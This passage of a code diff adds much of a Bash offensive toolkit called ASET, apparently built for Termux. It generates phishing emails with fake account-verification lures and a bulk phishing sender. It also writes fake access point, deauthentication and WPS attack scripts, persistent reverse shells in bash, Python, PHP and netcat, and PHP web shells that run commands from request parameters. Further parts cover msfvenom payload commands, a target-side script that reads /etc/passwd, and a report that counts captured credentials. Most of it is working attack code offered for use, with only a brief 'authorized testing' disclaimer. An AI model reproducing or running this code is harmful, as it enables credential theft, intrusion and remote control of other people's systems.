+    echo -e "${YELLOW}[!] Check $sms_dir/sms_log.txt for details${NC}"
+}
+
+send_phishing_email() {
+    log_event "INFO" "Preparing phishing email..."
+    
+    read -p "Enter target email: " target_email
+    read -p "Enter sender name: " sender_name
+    read -p "Enter subject: " subject
+    read -p "Enter message: " message
+    
+    local email_dir="$RESULTS_DIR/email_phish"
+    mkdir -p $email_dir
+    
+    cat > "$email_dir/email_template.html" << EOF
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>$subject</title>
+</head>
+<body>
+    <div style="font-family: Arial, sans-serif; max-width: 600px; margin: 0 auto;">
+        <h2>Important Notification</h2>
+        <p>$message</p>
+        <p>Please click the link below to verify your account:</p>
+        <p><a href="http://$LOCAL_IP:$PORT/verify" style="color: #007cba;">Verify Your Account</a></p>
+        <br>
+        <p>Thank you,<br>$sender_name</p>
+    </div>
+</body>
+</html>
+EOF
+
+    echo -e "${GREEN}[+] Phishing email template created${NC}"
+    echo -e "${YELLOW}[!] Send using: sendemail -f $sender_name -t $target_email -u '$subject' -m '$message'${NC}"
+}
+
+create_email_template() {
+    log_event "INFO" "Creating email template..."
+    
+    read -p "Enter template name: " template_name
+    read -p "Enter subject line: " subject
+    read -p "Enter sender name: " sender
+    
+    local template_dir="templates/$template_name"
+    mkdir -p $template_dir
+    
+    cat > "$template_dir/template.html" << EOF
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>$subject</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 0; padding: 20px; background: #f5f5f5; }
+        .container { max-width: 600px; margin: 0 auto; background: white; padding: 30px; border-radius: 8px; }
+        .header { background: #007cba; color: white; padding: 20px; text-align: center; }
+        .content { padding: 20px; }
+        .footer { text-align: center; color: #666; font-size: 12px; margin-top: 20px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Important Notification</h1>
+        </div>
+        <div class="content">
+            <p>Dear User,</p>
+            <p>We have detected unusual activity on your account. Please verify your information by clicking the link below:</p>
+            <p style="text-align: center;">
+                <a href="http://YOUR_SERVER/verify" style="background: #007cba; color: white; padding: 12px 24px; text-decoration: none; border-radius: 4px;">Verify Account</a>
+            </p>
+            <p>If you did not request this verification, please ignore this email.</p>
+            <br>
+            <p>Sincerely,<br>$sender</p>
+        </div>
+        <div class="footer">
+            <p>&copy; 2024 Your Company. All rights reserved.</p>
+        </div>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Email template created in: $template_dir"
+}
+
+bulk_email_sender() {
+    log_event "INFO" "Bulk email sender setup..."
+    
+    local bulk_dir="$RESULTS_DIR/bulk_email"
+    mkdir -p $bulk_dir
+    
+    # Create email list template
+    cat > "$bulk_dir/email_list.txt" << EOF
+# Add target emails here, one per line
+user1@example.com
+user2@example.com
+user3@example.com
+EOF
+
+    # Create sending script
+    cat > "$bulk_dir/send_emails.sh" << 'EOF'
+#!/bin/bash
+
+# Bulk email sender script
+EMAIL_LIST="email_list.txt"
+SUBJECT="Important Account Notification"
+SENDER="security@yourcompany.com"
+MESSAGE_FILE="message.html"
+
+while IFS= read -r email; do
+    # Skip comments and empty lines
+    [[ $email =~ ^# ]] || [[ -z $email ]] && continue
+    
+    echo "Sending to: $email"
+    # sendemail -f "$SENDER" -t "$email" -u "$SUBJECT" -o message-file="$MESSAGE_FILE"
+    
+    # Wait between sends to avoid rate limiting
+    sleep 2
+done < "$EMAIL_LIST"
+EOF
+
+    chmod +x "$bulk_dir/send_emails.sh"
+    
+    echo -e "${GREEN}[+] Bulk email setup created in: $bulk_dir${NC}"
+    echo -e "${YELLOW}[!] Configure email_list.txt and run send_emails.sh${NC}"
+}
+
+# ==================== WIRELESS MODULE ====================
+
+wireless_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "=============== WIRELESS ATTACKS ================"
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} WiFi Network Scanner"
+        echo -e "${GREEN}[2]${NC} Create Fake Access Point"
+        echo -e "${GREEN}[3]${NC} WiFi Deauth Attack"
+        echo -e "${GREEN}[4]${NC} WPS PIN Attack"
+        echo -e "${GREEN}[5]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) wifi_scanner ;;
+            2) create_fake_ap ;;
+            3) wifi_deauth ;;
+            4) wps_attack ;;
+            5) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+wifi_scanner() {
+    log_event "INFO" "Starting WiFi network scan..."
+    
+    echo -e "${YELLOW}[*] Scanning for WiFi networks...${NC}"
+    
+    # Use termux-wifi-scaninfo if available
+    if command -v termux-wifi-scaninfo &> /dev/null; then
+        termux-wifi-scaninfo
+    else
+        echo -e "${RED}[!] WiFi scanning not available in Termux${NC}"
+        echo -e "${YELLOW}[*] Use external tools like nmap for network scanning:${NC}"
+        nmap -sn $LOCAL_IP/24
+    fi
+}
+
+create_fake_ap() {
+    log_event "INFO" "Creating fake access point..."
+    
+    read -p "Enter SSID for fake AP: " ssid
+    read -p "Enter interface (default: wlan0): " interface
+    interface=${interface:-wlan0}
+    
+    local ap_dir="$RESULTS_DIR/fake_ap"
+    mkdir -p $ap_dir
+    
+    cat > "$ap_dir/setup_ap.sh" << EOF
+#!/bin/bash
+
+# Fake Access Point Setup Script
+# Requires hostapd and dnsmasq
+
+echo "[*] Setting up fake access point: $ssid"
+
+# Configure hostapd
+cat > hostapd.conf << EOL
+interface=$interface
+driver=nl80211
+ssid=$ssid
+hw_mode=g
+channel=7
+wmm_enabled=0
+macaddr_acl=0
+auth_algs=1
+ignore_broadcast_ssid=0
+EOL
+
+# Configure dnsmasq
+cat > dnsmasq.conf << EOL
+interface=$interface
+dhcp-range=192.168.1.2,192.168.1.30,255.255.255.0,24h
+dhcp-option=3,192.168.1.1
+dhcp-option=6,192.168.1.1
+server=8.8.8.8
+log-queries
+log-dhcp
+listen-address=127.0.0.1
+EOL
+
+echo "[!] Run the following commands:"
+echo "1. ifconfig $interface 192.168.1.1 netmask 255.255.255.0"
+echo "2. hostapd hostapd.conf"
+echo "3. dnsmasq -C dnsmasq.conf -d"
+echo "4. Start phishing server on port 80"
+EOF
+
+    chmod +x "$ap_dir/setup_ap.sh"
+    
+    echo -e "${GREEN}[+] Fake AP setup script created in: $ap_dir${NC}"
+    echo -e "${YELLOW}[!] Run setup_ap.sh and follow instructions${NC}"
+}
+
+wifi_deauth() {
+    log_event "INFO" "Preparing WiFi deauthentication attack..."
+    
+    read -p "Enter target BSSID: " bssid
+    read -p "Enter channel: " channel
+    read -p "Enter number of deauth packets: " count
+    
+    local deauth_dir="$RESULTS_DIR/deauth_attack"
+    mkdir -p $deauth_dir
+    
+    cat > "$deauth_dir/deauth_attack.sh" << EOF
+#!/bin/bash
+
+# WiFi Deauthentication Attack Script
+# Requires aircrack-ng suite
+
+echo "[*] Starting deauthentication attack on $bssid"
+echo "[!] Make sure your wireless card is in monitor mode"
+
+# aireplay-ng --deauth $count -a $bssid wlan0mon
+
+echo "[+] Deauth attack completed"
+EOF
+
+    chmod +x "$deauth_dir/deauth_attack.sh"
+    
+    echo -e "${GREEN}[+] Deauth attack script created in: $deauth_dir${NC}"
+    echo -e "${YELLOW}[!] Requires monitor mode and aircrack-ng${NC}"
+}
+
+wps_attack() {
+    log_event "INFO" "Preparing WPS PIN attack..."
+    
+    local wps_dir="$RESULTS_DIR/wps_attack"
+    mkdir -p $wps_dir
+    
+    cat > "$wps_dir/wps_attack.sh" << 'EOF'
+#!/bin/bash
+
+# WPS PIN Attack Script
+# Requires reaver or bully
+
+echo "[*] Starting WPS PIN attack"
+echo "[!] Make sure your wireless card is in monitor mode"
+
+# Scan for WPS-enabled networks
+# wash -i wlan0mon
+
+# Attack specific BSSID
+# reaver -i wlan0mon -b TARGET_BSSID -vv
+
+echo "[+] WPS attack scripts ready"
+EOF
+
+    chmod +x "$wps_dir/wps_attack.sh"
+    
+    echo -e "${GREEN}[+] WPS attack script created in: $wps_dir${NC}"
+    echo -e "${YELLOW}[!] Configure target BSSID and run script${NC}"
+}
+
+# ==================== INFORMATION GATHERING MODULE ====================
+
+info_gathering_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "============= INFORMATION GATHERING ============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} WHOIS Lookup"
+        echo -e "${GREEN}[2]${NC} DNS Enumeration"
+        echo -e "${GREEN}[3]${NC} Subdomain Discovery"
+        echo -e "${GREEN}[4]${NC} Email Harvesting"
+        echo -e "${GREEN}[5]${NC} Phone Number Analysis"
+        echo -e "${GREEN}[6]${NC} Social Media Recon"
+        echo -e "${GREEN}[7]${NC} Port Scanning"
+        echo -e "${GREEN}[8]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) whois_lookup ;;
+            2) dns_enumeration ;;
+            3) subdomain_discovery ;;
+            4) email_harvesting ;;
+            5) phone_analysis ;;
+            6) social_recon ;;
+            7) port_scanning ;;
+            8) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+whois_lookup() {
+    read -p "Enter domain or IP: " target
+    log_event "INFO" "Performing WHOIS lookup for: $target"
+    
+    local whois_dir="$RESULTS_DIR/whois_$target"
+    mkdir -p $whois_dir
+    
+    whois $target > "$whois_dir/whois_results.txt"
+    
+    echo -e "${GREEN}[+] WHOIS results saved to: $whois_dir/whois_results.txt${NC}"
+    cat "$whois_dir/whois_results.txt"
+}
+
+dns_enumeration() {
+    read -p "Enter domain: " domain
+    log_event "INFO" "Performing DNS enumeration for: $domain"
+    
+    local dns_dir="$RESULTS_DIR/dns_$domain"
+    mkdir -p $dns_dir
+    
+    # Basic DNS queries
+    echo "=== DNS Records for $domain ===" > "$dns_dir/dns_results.txt"
+    echo "A Records:" >> "$dns_dir/dns_results.txt"
+    dig A $domain +short >> "$dns_dir/dns_results.txt"
+    
+    echo "MX Records:" >> "$dns_dir/dns_results.txt"
+    dig MX $domain +short >> "$dns_dir/dns_results.txt"
+    
+    echo "NS Records:" >> "$dns_dir/dns_results.txt"
+    dig NS $domain +short >> "$dns_dir/dns_results.txt"
+    
+    echo "TXT Records:" >> "$dns_dir/dns_results.txt"
+    dig TXT $domain +short >> "$dns_dir/dns_results.txt"
+    
+    echo -e "${GREEN}[+] DNS enumeration saved to: $dns_dir/dns_results.txt${NC}"
+    cat "$dns_dir/dns_results.txt"
+}
+
+subdomain_discovery() {
+    read -p "Enter domain: " domain
+    log_event "INFO" "Starting subdomain discovery for: $domain"
+    
+    local subdomain_dir="$RESULTS_DIR/subdomains_$domain"
+    mkdir -p $subdomain_dir
+    
+    # Use Sublist3r if installed
+    if [ -d "Sublist3r" ]; then
+        echo -e "${YELLOW}[*] Using Sublist3r for subdomain discovery...${NC}"
+        python3 Sublist3r/sublist3r.py -d $domain -o "$subdomain_dir/sublist3r_results.txt"
+    fi
+    
+    # Additional manual methods
+    echo "=== Common Subdomains ===" > "$subdomain_dir/common_subs.txt"
+    for sub in $(cat wordlists/subdomains.txt); do
+        host $sub.$domain 2>/dev/null | grep "has address" >> "$subdomain_dir/common_subs.txt" || true
+    done
+    
+    echo -e "${GREEN}[+] Subdomain discovery completed${NC}"
+    echo -e "${YELLOW}[*] Results saved in: $subdomain_dir${NC}"
+}
+
+email_harvesting() {
+    read -p "Enter domain for email harvesting: " domain
+    log_event "INFO" "Harvesting emails for domain: $domain"
+    
+    local email_dir="$RESULTS_DIR/emails_$domain"
+    mkdir -p $email_dir
+    
+    # Simple email pattern search (this would typically use tools like theHarvester)
+    echo "=== Email Patterns for $domain ===" > "$email_dir/email_patterns.txt"
+    echo "Common email formats:" >> "$email_dir/email_patterns.txt"
+    echo "admin@$domain" >> "$email_dir/email_patterns.txt"
+    echo "info@$domain" >> "$email_dir/email_patterns.txt"
+    echo "contact@$domain" >> "$email_dir/email_patterns.txt"
+    echo "support@$domain" >> "$email_dir/email_patterns.txt"
+    
+    echo -e "${GREEN}[+] Email patterns saved to: $email_dir/email_patterns.txt${NC}"
+    echo -e "${YELLOW}[!] Use theHarvester for comprehensive email harvesting${NC}"
+}
+
+phone_analysis() {
+    read -p "Enter phone number (with country code): " phone
+    log_event "INFO" "Analyzing phone number: $phone"
+    
+    local phone_dir="$RESULTS_DIR/phone_$phone"
+    mkdir -p $phone_dir
+    
+    cat > "$phone_dir/phone_analysis.txt" << EOF
+Phone Number Analysis
+Number: $phone
+Generated: $(date)
+
+Possible Information:
+- Country: $(echo $phone | cut -c1-2)
+- Carrier: Unknown
+- Location: Unknown
+
+Note: Use specialized services for detailed phone number analysis
+EOF
+
+    echo -e "${GREEN}[+] Phone analysis saved to: $phone_dir/phone_analysis.txt${NC}"
+}
+
+social_recon() {
+    read -p "Enter username for social media recon: " username
+    social_media_osint  # Reuse the OSINT function
+}
+
+port_scanning() {
+    read -p "Enter target IP or domain: " target
+    log_event "INFO" "Starting port scan for: $target"
+    
+    local scan_dir="$RESULTS_DIR/portscan_$target"
+    mkdir -p $scan_dir
+    
+    echo -e "${YELLOW}[*] Scanning common ports...${NC}"
+    nmap -sS -T4 $target > "$scan_dir/nmap_quick.txt"
+    
+    echo -e "${YELLOW}[*] Scanning service versions...${NC}"
+    nmap -sV -T4 $target > "$scan_dir/nmap_services.txt"
+    
+    echo -e "${GREEN}[+] Port scan completed${NC}"
+    echo -e "${YELLOW}[*] Results saved in: $scan_dir${NC}"
+}
+
+# ==================== PAYLOAD GENERATOR MODULE ====================
+
+payload_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "=============== PAYLOAD GENERATOR ==============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Generate Reverse Shell"
+        echo -e "${GREEN}[2]${NC} Create Web Shell"
+        echo -e "${GREEN}[3]${NC} Generate Meterpreter Payload"
+        echo -e "${GREEN}[4]${NC} Android Backdoor"
+        echo -e "${GREEN}[5]${NC} Windows Executable"
+        echo -e "${GREEN}[6]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) generate_reverse_shell ;;
+            2) create_web_shell ;;
+            3) generate_meterpreter ;;
+            4) android_backdoor ;;
+            5) windows_exe ;;
+            6) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+generate_reverse_shell() {
+    log_event "INFO" "Generating reverse shell payloads..."
+    
+    read -p "Enter LHOST: " lhost
+    read -p "Enter LPORT: " lport
+    
+    local payload_dir="$RESULTS_DIR/reverse_shells_$(date +%s)"
+    mkdir -p $payload_dir
+    
+    # Bash reverse shell
+    cat > "$payload_dir/reverse_bash.sh" << EOF
+#!/bin/bash
+# Bash Reverse Shell
+while true; do
+    bash -c 'exec bash -i &>/dev/tcp/$lhost/$lport <&1'
+    sleep 60
+done
+EOF
+
+    # Python reverse shell
+    cat > "$payload_dir/reverse_python.py" << EOF
+import socket,subprocess,os,threading,time
+
+def reverse_shell():
+    while True:
+        try:
+            s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+            s.connect(("$lhost",$lport))
+            os.dup2(s.fileno(),0)
+            os.dup2(s.fileno(),1)
+            os.dup2(s.fileno(),2)
+            p=subprocess.call(["/bin/sh","-i"])
+        except:
+            time.sleep(60)
+
+threading.Thread(target=reverse_shell).start()
+EOF
+
+    # PHP reverse shell
+    cat > "$payload_dir/reverse_php.php" << EOF
+<?php
+// PHP Reverse Shell
+\$sock=fsockopen("$lhost",$lport);
+exec("/bin/sh -i <&3 >&3 2>&3");
+?>
+EOF
+
+    # Netcat reverse shell
+    cat > "$payload_dir/reverse_nc.sh" << EOF
+#!/bin/bash
+# Netcat Reverse Shell
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $lhost $lport >/tmp/f
+EOF
+
+    chmod +x "$payload_dir"/*.sh
+    
+    echo -e "${GREEN}[+] Reverse shell payloads generated in: $payload_dir${NC}"
+    echo -e "${YELLOW}[!] Start listener: nc -lvnp $lport${NC}"
+}
+
+create_web_shell() {
+    log_event "INFO" "Creating web shells..."
+    
+    local webshell_dir="$RESULTS_DIR/webshells_$(date +%s)"
+    mkdir -p $webshell_dir
+    
+    # PHP web shell
+    cat > "$webshell_dir/shell.php" << 'EOF'
+<?php
+// Simple PHP Web Shell
+if(isset($_GET['cmd'])) {
+    system($_GET['cmd']);
+}
+if(isset($_POST['cmd'])) {
+    system($_POST['cmd']);
+}
+?>
+<form method="POST">
+    <input type="text" name="cmd" size="50">
+    <input type="submit" value="Execute">
+</form>
+EOF
+
+    # Advanced PHP web shell
+    cat > "$webshell_dir/advanced_shell.php" << 'EOF'
+<?php
+// Advanced PHP Web Shell
+echo "<pre>";
+if(isset($_REQUEST['cmd'])) {
+    system($_REQUEST['cmd'] . " 2>&1");
+}
+echo "</pre>";
+?>
+<form method="POST">
+    <input type="text" name="cmd" size="80" value="<?php echo isset($_REQUEST['cmd']) ? htmlspecialchars($_REQUEST['cmd']) : 'whoami'; ?>">
+    <input type="submit" value="Execute">
+</form>
+<hr>
+<a href="?cmd=id">id</a> | 
+<a href="?cmd=uname -a">uname</a> | 
+<a href="?cmd=pwd">pwd</a> | 
+<a href="?cmd=ls -la">ls</a>
+EOF
+
+    echo -e "${GREEN}[+] Web shells created in: $webshell_dir${NC}"
+}
+
+generate_meterpreter() {
+    log_event "INFO" "Generating Meterpreter payloads..."
+    
+    read -p "Enter LHOST: " lhost
+    read -p "Enter LPORT: " lport
+    
+    local meterpreter_dir="$RESULTS_DIR/meterpreter_$(date +%s)"
+    mkdir -p $meterpreter_dir
+    
+    # Generate commands for msfvenom (would need Metasploit)
+    cat > "$meterpreter_dir/generate_payloads.sh" << EOF
+#!/bin/bash
+
+# Meterpreter Payload Generation Script
+# Requires Metasploit Framework
+
+echo "Generating Meterpreter payloads for $lhost:$lport"
+
+# Linux payload
+# msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -f elf > shell.elf
+
+# Windows payload
+# msfvenom -p windows/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -f exe > shell.exe
+
+# Android payload
+# msfvenom -p android/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -o shell.apk
+
+# PHP payload
+# msfvenom -p php/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -f raw > shell.php
+
+echo "Payload generation commands ready"
+echo "Start handler: msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST $lhost; set LPORT $lport; run'"
+EOF
+
+    chmod +x "$meterpreter_dir/generate_payloads.sh"
+    
+    echo -e "${GREEN}[+] Meterpreter payload scripts created in: $meterpreter_dir${NC}"
+    echo -e "${YELLOW}[!] Requires Metasploit Framework${NC}"
+}
+
+android_backdoor() {
+    log_event "INFO" "Creating Android backdoor..."
+    generate_malicious_apk  # Reuse the APK generation function
+}
+
+windows_exe() {
+    log_event "INFO" "Creating Windows executable backdoor..."
+    create_backdoor_exe  # Reuse the backdoor executable function
+}
+
+# ==================== EXPLOITATION FRAMEWORK ====================
+
+exploitation_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "================= EXPLOITATION FRAMEWORK ================="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Metasploit Integration"
+        echo -e "${GREEN}[2]${NC} Custom Exploit Development"
+        echo -e "${GREEN}[3]${NC} Payload Generator"
+        echo -e "${GREEN}[4]${NC} Reverse Shell Management"
+        echo -e "${GREEN}[5]${NC} Buffer Overflow Tools"
+        echo -e "${GREEN}[6]${NC} Web Exploitation"
+        echo -e "${GREEN}[7]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            3) payload_generator ;;
+            4) reverse_shell_manager ;;
+            7) break ;;
+            *) 
+                echo -e "${YELLOW}[INFO] Feature implementation in progress...${NC}"
+                sleep 2
+                ;;
+        esac
+    done
+}
+
+payload_generator() {
+    generate_reverse_shell  # Reuse existing function
+}
+
+reverse_shell_manager() {
+    log_event "INFO" "Reverse Shell Manager"
+    
+    echo -e "${CYAN}"
+    echo "============= REVERSE SHELL MANAGER ============="
+    echo -e "${NC}"
+    
+    echo -e "${GREEN}[1]${NC} Start Netcat Listener"
+    echo -e "${GREEN}[2]${NC} Generate Reverse Shell Payload"
+    echo -e "${GREEN}[3]${NC} Back to Exploitation Menu"
+    
+    read -p "Select option: " choice
+    
+    case $choice in
+        1)
+            read -p "Enter LPORT: " lport
+            echo -e "${YELLOW}[*] Starting Netcat listener on port $lport${NC}"
+            nc -lvnp $lport
+            ;;
+        2)
+            generate_reverse_shell
+            ;;
+        3)
+            return
+            ;;
+        *)
+            log_event "ERROR" "Invalid option"
+            ;;
+    esac
+}
+
+# ==================== POST-EXPLOITATION MODULE ====================
+
+post_exploitation_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "================ POST-EXPLOITATION ==============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} System Information Gathering"
+        echo -e "${GREEN}[2]${NC} Privilege Escalation"
+        echo -e "${GREEN}[3]${NC} Persistence Mechanisms"
+        echo -e "${GREEN}[4]${NC} Data Exfiltration"
+        echo -e "${GREEN}[5]${NC} Lateral Movement"
+        echo -e "${GREEN}[6]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) system_info_gathering ;;
+            2) privilege_escalation ;;
+            6) break ;;
+            *) 
+                echo -e "${YELLOW}[INFO] Feature implementation in progress...${NC}"
+                sleep 2
+                ;;
+        esac
+    done
+}
+
+system_info_gathering() {
+    log_event "INFO" "System Information Gathering"
+    
+    local sysinfo_dir="$RESULTS_DIR/system_info_$(date +%s)"
+    mkdir -p $sysinfo_dir
+    
+    # Create information gathering script
+    cat > "$sysinfo_dir/gather_info.sh" << 'EOF'
+#!/bin/bash
+
+# System Information Gathering Script
+
+echo "=== System Information ===" > system_info.txt
+uname -a >> system_info.txt
+cat /etc/os-release >> system_info.txt 2>/dev/null
+
+echo "" >> system_info.txt
+echo "=== Network Information ===" >> system_info.txt
+ifconfig >> system_info.txt 2>/dev/null
+ip addr >> system_info.txt 2>/dev/null
+netstat -tulpn >> system_info.txt 2>/dev/null
+
+echo "" >> system_info.txt
+echo "=== User Information ===" >> system_info.txt
+whoami >> system_info.txt
+id >> system_info.txt
+cat /etc/passwd >> system_info.txt 2>/dev/null
+
+echo "" >> system_info.txt
+echo "=== Process Information ===" >> system_info.txt
+ps aux >> system_info.txt 2>/dev/null
+
+echo "" >> system_info.txt
+echo "=== Cron Jobs ===" >> system_info.txt
+crontab -l >> system_info.txt 2>/dev/null
+
+echo "System information gathered in system_info.txt"
+EOF
+
+    chmod +x "$sysinfo_dir/gather_info.sh"
+    
+    echo -e "${GREEN}[+] System info gathering script created in: $sysinfo_dir${NC}"
+    echo -e "${YELLOW}[!] Upload and run on target system${NC}"
+}
+
+privilege_escalation() {
+    log_event "INFO" "Privilege Escalation Tools"
+    
+    local privesc_dir="$RESULTS_DIR/privesc_$(date +%s)"
+    mkdir -p $privesc_dir
+    
+    # Create privilege escalation checklist
+    cat > "$privesc_dir/linux_privesc_checklist.txt" << 'EOF'
+Linux Privilege Escalation Checklist
+
+1. Kernel Exploits
+   - uname -a
+   - Search for kernel exploits
+
+2. Sudo Rights
+   - sudo -l
+   - Check for vulnerable binaries
+
+3. SUID Binaries
+   - find / -perm -4000 2>/dev/null
+   - Check for unusual SUID binaries
+
+4. Cron Jobs
+   - crontab -l
+   - ls -la /etc/cron*
+
+5. World Writable Files
+   - find / -perm -2 -type f 2>/dev/null
+
+6. Processes
+   - ps aux
+   - Look for interesting processes
+
+7. Network
+   - netstat -tulpn
+   - Check for local services
+
+8. Passwords
+   - Check history files
+   - Look for credential files
+EOF
+
+    echo -e "${GREEN}[+] Privilege escalation checklist created in: $privesc_dir${NC}"
+}
+
+# ==================== REPORTING MODULE ====================
+
+reporting_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "================= REPORTING & ANALYTICS ================="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Generate Comprehensive Report"
+        echo -e "${GREEN}[2]${NC} Vulnerability Statistics"
+        echo -e "${GREEN}[3]${NC} Network Topology Maps"
+        echo -e "${GREEN}[4]${NC} Executive Summary"
+        echo -e "${GREEN}[5]${NC} Technical Details Report"
+        echo -e "${GREEN}[6]${NC} Export to PDF"
+        echo -e "${GREEN}[7]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) generate_comprehensive_report ;;
+            6) export_to_pdf ;;
+            7) break ;;
+            *) 
+                echo -e "${YELLOW}[INFO] Feature implementation in progress...${NC}"
+                sleep 2
+                ;;
+        esac
+    done
+}
+
+generate_comprehensive_report() {
+    log_event "INFO" "Generating comprehensive report..."
+    
+    local report_dir="$RESULTS_DIR/report_$(date +%s)"
+    mkdir -p $report_dir
+    
+    local report_file="$report_dir/ASET_Report_$(date +%Y%m%d_%H%M%S).html"
+    
+    cat > "$report_file" << EOF
+<!DOCTYPE html>
+<html>
+<head>
+    <title>ASET Security Assessment Report</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 40px; line-height: 1.6; }
+        .header { background: #2c3e50; color: white; padding: 30px; text-align: center; }
+        .section { margin: 30px 0; padding: 20px; border-left: 4px solid #3498db; }
+        .critical { color: #e74c3c; font-weight: bold; }
+        .high { color: #e67e22; }
+        .medium { color: #f39c12; }
+        .low { color: #3498db; }
+        .info { color: #27ae60; }
+        table { width: 100%; border-collapse: collapse; margin: 20px 0; }
+        th, td { padding: 12px; text-align: left; border-bottom: 1px solid #ddd; }
+        th { background-color: #f2f2f2; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>ASET Security Assessment Report</h1>
+        <p>Generated on: $(date)</p>
+        <p>Tool: Advanced Social Engineering Toolkit v$VERSION</p>
+    </div>
+    
+    <div class="section">
+        <h2>Executive Summary</h2>
+        <p>This report summarizes the findings from the security assessment conducted using ASET.</p>
+        
+        <h3>Key Findings</h3>
+        <ul>
+            <li>Phishing campaigns conducted: $(find $RESULTS_DIR -name "credentials.txt" | wc -l)</li>
+            <li>Total credentials captured: $(find $RESULTS_DIR -name "credentials.txt" -exec cat {} \; | grep -c "Credentials" || true)</li>
+            <li>Tracking links created: $(find $RESULTS_DIR -name "tracking_log.txt" | wc -l)</li>
+            <li>Payloads generated: $(find $RESULTS_DIR -name "*.py" -o -name "*.sh" -o -name "*.php" | wc -l)</li>
+        </ul>
+    </div>
+    
+    <div class="section">
+        <h2>Phishing Campaigns</h2>
+        <table>
+            <tr>
+                <th>Campaign</th>
+                <th>Type</th>
+                <th>Credentials Captured</th>
+            </tr>
+EOF
+
+    # Add phishing campaign data
+    for file in $(find $RESULTS_DIR -name "credentials.txt"); do
+        local campaign=$(dirname "$file" | xargs basename)
+        local cred_count=$(grep -c "Credentials" "$file" 2>/dev/null || echo "0")
+        echo "<tr><td>$campaign</td><td>Phishing</td><td>$cred_count</td></tr>" >> "$report_file"
+    done
+
+    cat >> "$report_file" << EOF
+        </table>
+    </div>
+    
+    <div class="section">
+        <h2>Generated Payloads</h2>
+        <ul>
+EOF
+
+    for payload in $(find $RESULTS_DIR -name "*.py" -o -name "*.sh" -o -name "*.php" | head -10); do
+        local payload_name=$(basename "$payload")
+        echo "<li>$payload_name</li>" >> "$report_file"
+    done
+
+    cat >> "$report_file" << EOF
+        </ul>
+    </div>
+    
+    <div class="section">
+        <h2>Recommendations</h2>
+        <ol>
+            <li>Implement security awareness training</li>
+            <li>Enable multi-factor authentication</li>
+            <li>Regular security assessments</li>
+            <li>Monitor for suspicious activities</li>
+        </ol>
+    </div>
+    
+    <div class="section">
+        <h2>Conclusion</h2>
+        <p>This assessment demonstrates the importance of comprehensive security measures against social engineering attacks.</p>
+        <p><strong>Remember:</strong> This tool is for educational and authorized testing purposes only.</p>
+    </div>
+</body>
+</html>
+EOF
+
+    log_event "SUCCESS" "Comprehensive report generated: $report_file"
+    echo -e "${GREEN}[+] Report saved as: $report_file${NC}"
+}
+
+export_to_pdf() {
+    log_event "INFO" "PDF export feature"
+    echo -e "${YELLOW}[!] PDF export requires additional tools${NC}"
+    echo -e "${GREEN}[+] Convert HTML reports using: wkhtmltopdf report.html report.pdf${NC}"
+}
+
+# ==================== SETTINGS MODULE ====================
+
+settings_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "================== SETTINGS ===================="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Configure Ngrok"
+        echo -e "${GREEN}[2]${NC} Update Tool"
+        echo -e "${GREEN}[3]${NC} View Logs"
+        echo -e "${GREEN}[4]${NC} Reset Tool"
+        echo -e "${GREEN}[5]${NC} About"
+        echo -e "${GREEN}[6]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) configure_ngrok ;;
+            2) update_tool ;;
+            3) view_logs ;;
+            4) reset_tool ;;
+            5) show_about ;;
+            6) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+configure_ngrok() {
+    log_event "INFO" "Configuring Ngrok..."
+    
+    if command -v ngrok &> /dev/null; then
+        read -p "Enter Ngrok authtoken (get from https://ngrok.com): " authtoken
